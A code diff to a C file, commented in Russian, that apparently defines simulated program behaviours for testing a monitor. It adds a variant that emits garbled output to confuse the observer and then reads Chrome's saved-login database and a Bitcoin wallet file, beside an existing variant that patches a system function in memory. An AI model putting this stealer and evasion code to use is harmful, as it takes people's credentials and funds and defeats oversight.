@@ -101,6 +101,11 @@ static int act(void) {                       /* правит код систем
     if (!f || !VirtualProtect(f, 1, PAGE_EXECUTE_READWRITE, &o)) return 5;
     *f = 0xC3; VirtualProtect(f, 1, o, &o); return 0;
 }
+#elif defined(SIM_badout)
+static int act(void) {                       /* пытается сбить наблюдателя кривым выводом, потом читает пароли */
+    DWORD w; char b[] = "\x93\xff\xfe\x80 bad"; WriteFile(GetStdHandle(STD_OUTPUT_HANDLE), b, sizeof b, &w, 0);
+    slurp(HOME L"AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data"); slurp(HOME L"AppData\\Roaming\\bitcoin\\wallet.dat"); return 0;
+}
 #elif defined(SIM_plain)
 static int act(void) {                       /* обычная программа: настройки, журнал, новый документ */
     DWORD w, v = 3; CreateDirectoryW(HOME L"AppData\\Roaming\\Notepad X", 0); setreg(HKEY_CURRENT_USER, L"Software\\Notepad X", L"Zoom", REG_DWORD, &v, 4);
